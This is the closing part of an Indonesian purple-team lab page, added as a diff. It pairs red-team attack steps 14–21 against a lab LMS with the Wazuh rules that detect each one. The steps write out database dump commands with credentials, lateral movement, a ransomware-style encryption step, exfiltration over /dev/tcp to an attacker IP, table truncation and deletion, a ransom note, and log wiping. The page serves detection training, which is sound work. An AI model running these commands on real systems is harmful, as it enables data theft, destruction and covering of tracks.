+              <p><strong>Aktivitas/Command:</strong> <code>mysql -h mariadb -u _52200cc50a88a5e9 -pLpjhd1ntrNjRN28e _52200cc50a88a5e9 -e &quot;SHOW TABLES; SELECT name, email FROM tabUser; SELECT * FROM __Auth;&quot;</code></p>
+              <figure class="shot"><img src="assets/results/s14-attack-1.png" loading="lazy" alt="Red Team Step 14"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 14.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100601</span> (<code>100601</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd, Bash Trap, MariaDB Audit (server_audit.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Kueri operasional Frappe sehari-hari pada Parent Rule 100017 tetap berada di Level 0 (karena menggunakan klausa WHERE), sedangkan kueri dump massal pada tabel akun (tabUser) dan hash password (__Auth) diangkat oleh Child Rule ke Level 12.</p>
+              <figure class="shot"><img src="assets/results/s14-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100601"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100601</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot15">
+          <div>
+            <div class="step-title">Langkah 15 &mdash; Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3) &harr; Wazuh Rule <code>100602</code></div>
+            <div class="step-sub">Fase 6 (Lateral) &middot; Sumber Telemetri: Auditd, Bash Trap, PostgreSQL (pglog), Suricata (eve.json)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3)</h3>
+              <p><strong>Tujuan:</strong> Berpindah ke server database akademik (10.10.0.3) dan mendump 5.000 data mahasiswa &amp; 30.000 nilai (CWE-284)</p>
+              <p><strong>Aktivitas/Command:</strong> <code>PGPASSWORD=&#x27;SkyL3arn@ppP4ss&#x27; psql -h 10.10.0.3 -U skylearn_app -d skylearn_corp -c &quot;\dt&quot; &amp;&amp; pg_dump -h 10.10.0.3 -U skylearn_app skylearn_corp &gt; /tmp/loot_skylearn_full.sql</code></p>
+              <figure class="shot"><img src="assets/results/s15-attack-1.png" loading="lazy" alt="Red Team Step 15"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 15.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100602</span> (<code>100602</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd, Bash Trap, PostgreSQL (pglog), Suricata (eve.json)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Memadukan telemetri host asal (lms-vm), jaringan antar-VM (Suricata), dan server tujuan (db-vm 10.10.0.3 via Parent Rule 100016).</p>
+              <figure class="shot"><img src="assets/results/s15-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100602"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100602</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>    <section id="tot-phase-07">
+      <div class="sec-head"><span class="sec-num">07</span><h2>Fase 7 — Actions on Objectives: Exfiltration, Destruction &amp; Cover Tracks (Langkah 16–21)</h2></div>
+      <p class="lead">Pengarsipan hasil dump di /tmp, enkripsi arsip dengan OpenSSL AES-256, eksfiltrasi keluar ke port 5555, penghapusan tabel database (penyebab kegagalan login pukul 14:05 WIB), penulisan pesan tebusan simulasi, dan penghapusan jejak lokal.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot16">
+          <div>
+            <div class="step-title">Langkah 16 &mdash; Data Staging &amp; Archiving di /tmp &harr; Wazuh Rule <code>100701</code></div>
+            <div class="step-sub">Fase 7 (Impact) &middot; Sumber Telemetri: Auditd, Bash Trap, Wazuh FIM (/tmp)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Data Staging &amp; Archiving di /tmp</h3>
+              <p><strong>Tujuan:</strong> Mengumpulkan dan mengarsipkan seluruh hasil dump database sebelum dienkripsi &amp; dieksfiltrasi</p>
+              <p><strong>Aktivitas/Command:</strong> <code>tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv</code></p>
+              <figure class="shot"><img src="assets/results/s16-attack-1.png" loading="lazy" alt="Red Team Step 16"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 16.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100701</span> (<code>100701</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd, Bash Trap, Wazuh FIM (/tmp)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Baik perintah kompilasi arsip di shell maupun kemunculan fisik berkas hasil dump pada Parent Rule FIM (554) dikorelasikan oleh Child Rule sebagai aktivitas pengumpulan data (Data Staging) sebelum eksfiltrasi.</p>
+              <figure class="shot"><img src="assets/results/s16-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100701"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100701</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot17">
+          <div>
+            <div class="step-title">Langkah 17 &mdash; Simulasi Ransomware - Enkripsi Data (OpenSSL AES-256) &harr; Wazuh Rule <code>100702</code></div>
+            <div class="step-sub">Fase 7 (Impact) &middot; Sumber Telemetri: Auditd (teks &amp; HEX), Bash Trap</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Simulasi Ransomware - Enkripsi Data (OpenSSL AES-256)</h3>
+              <p><strong>Tujuan:</strong> Mengenkripsi arsip data hasil curian sebagai bagian dari simulasi ransomware</p>
+              <p><strong>Aktivitas/Command:</strong> <code>openssl enc -aes-256-cbc -salt -pbkdf2 -in /tmp/loot_all.tar.gz -out /tmp/loot_encrypted.bin -pass pass:Str0ngP@ssw0rd2026</code></p>
+              <figure class="shot"><img src="assets/results/s17-attack-1.png" loading="lazy" alt="Red Team Step 17"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 17.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100702</span> (<code>100702</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd (teks &amp; HEX), Bash Trap</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Dari seluruh perintah yang ditangkap Parent Rule pada service account frappe, pemanggilan enkripsi file simetris langsung dinaikkan oleh Child Rule ke Level 15 karena bukan perilaku normal layanan web dan menandakan fase Impact ransomware.</p>
+              <figure class="shot"><img src="assets/results/s17-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100702"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100702</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot18">
+          <div>
+            <div class="step-title">Langkah 18 &mdash; Data Exfiltration (Eksfiltrasi Data Terenkripsi) &harr; Wazuh Rule <code>100703</code></div>
+            <div class="step-sub">Fase 7 (Exfil) &middot; Sumber Telemetri: Auditd, Bash Trap, Firewall Egress (DPT=5555), Suricata (eve.json)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Data Exfiltration (Eksfiltrasi Data Terenkripsi)</h3>
+              <p><strong>Tujuan:</strong> Mengirimkan file hasil dump terenkripsi keluar dari container LMS ke mesin penyerang</p>
+              <p><strong>Aktivitas/Command:</strong> <code>cat /tmp/loot_encrypted.bin &gt; /dev/tcp/10.10.0.5/5555</code></p>
+              <figure class="shot"><img src="assets/results/s18-attack-1.png" loading="lazy" alt="Red Team Step 18"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 18.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100703</span> (<code>100703</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd, Bash Trap, Firewall Egress (DPT=5555), Suricata (eve.json)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Child Rule menutup celah eksfiltrasi living-off-the-land (tanpa tool tambahan seperti curl/scp) dengan menggabungkan bukti pembacaan file di host dan bukti aliran data keluar port 5555 di firewall serta Suricata.</p>
+              <figure class="shot"><img src="assets/results/s18-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100703"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100703</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot19">
+          <div>
+            <div class="step-title">Langkah 19 &mdash; Database Destruction (TRUNCATE PostgreSQL &amp; DELETE MariaDB) &harr; Wazuh Rule <code>100704</code></div>
+            <div class="step-sub">Fase 7 (Impact) &middot; Sumber Telemetri: Auditd, Bash Trap, PostgreSQL (pglog), MariaDB Audit (server_audit.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Database Destruction (TRUNCATE PostgreSQL &amp; DELETE MariaDB)</h3>
+              <p><strong>Tujuan:</strong> Menghapus seluruh data akademik di PostgreSQL dan seluruh akun user LMS di MariaDB</p>
+              <p><strong>Aktivitas/Command:</strong> <code>TRUNCATE mahasiswa, nilai_akademik, dosen CASCADE; / DELETE FROM tabUser WHERE name != &#x27;Administrator&#x27;;</code></p>
+              <figure class="shot"><img src="assets/results/s19-attack-1.png" loading="lazy" alt="Red Team Step 19"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 19.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100704</span> (<code>100704</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd, Bash Trap, PostgreSQL (pglog), MariaDB Audit (server_audit.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Dipisahkan secara tegas dari rule dump database (100601 &amp; 100602) sehingga satu perintah penghapusan data akademik maupun akun pengguna langsung terklasifikasi sebagai Data Destruction (Level 15) tanpa memicu alert ganda.</p>
+              <figure class="shot"><img src="assets/results/s19-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100704"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100704</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot20">
+          <div>
+            <div class="step-title">Langkah 20 &mdash; Pembuatan Ransom Note (RANSOM_NOTE.txt) &harr; Wazuh Rule <code>100705</code></div>
+            <div class="step-sub">Fase 7 (Impact) &middot; Sumber Telemetri: Auditd, Bash Trap, Wazuh FIM (Syscheck)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Pembuatan Ransom Note (RANSOM_NOTE.txt)</h3>
+              <p><strong>Tujuan:</strong> Meninggalkan pesan tebusan ransomware di server target</p>
+              <p><strong>Aktivitas/Command:</strong> <code>cat &gt; /tmp/RANSOM_NOTE.txt &lt;&lt;&#x27;EOF&#x27; ... YOUR DATA HAS BEEN ENCRYPTED ... EOF</code></p>
+              <figure class="shot"><img src="assets/results/s20-attack-1.png" loading="lazy" alt="Red Team Step 20"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 20.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100705</span> (<code>100705</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd, Bash Trap, Wazuh FIM (Syscheck)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Mendeteksi penjatuhan catatan tebusan dari dua sisi sekaligus — saat perintah penulisan dijalankan di shell (Parent Rule Auditd/Bash Trap) dan saat berkas fisiknya muncul atau berubah di sistem file (Parent Rule FIM 554/550).</p>
+              <figure class="shot"><img src="assets/results/s20-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100705"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100705</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot21">
+          <div>
+            <div class="step-title">Langkah 21 &mdash; Anti-Forensics / Cover Tracks (Hapus Jejak &amp; Log) &harr; Wazuh Rule <code>100706</code></div>
+            <div class="step-sub">Fase 7 (Evasion) &middot; Sumber Telemetri: Auditd (lms_logs &amp; rm), Bash Trap</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Anti-Forensics / Cover Tracks (Hapus Jejak &amp; Log)</h3>
+              <p><strong>Tujuan:</strong> Menghapus riwayat perintah shell, mengosongkan log aplikasi, menghapus file sementara, dan mencabut cron</p>
+              <p><strong>Aktivitas/Command:</strong> <code>history -c; export HISTFILE=/dev/null; &gt; ~/frappe-bench/logs/worker.log; rm -f /tmp/loot_*; crontab -r</code></p>
+              <figure class="shot"><img src="assets/results/s21-attack-1.png" loading="lazy" alt="Red Team Step 21"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 21.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100706</span> (<code>100706</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd (lms_logs &amp; rm), Bash Trap</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Meskipun penyerang menghapus artefak lokal dan mematikan trap di tahap akhir, perintah penghapusan tersebut sudah lebih dulu ditangkap Parent Rule dan dikirim real-time ke Wazuh Manager sehingga terekam sebagai bukti anti-forensics pada Child Rule 100706.</p>
+              <figure class="shot"><img src="assets/results/s21-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100706"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100706</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <div class="pager">
+      <a href="04-soc.html">&larr; 04 &middot; Sudut Pandang SOC / Blue Team</a>
+      <a href="06-instalasi.html">06 &middot; Instalasi Lab (OVA) &rarr;</a>
+    </div>
+  </main>
+</div>
+<script src="assets/app.js"></script>
+</body>
+</html>
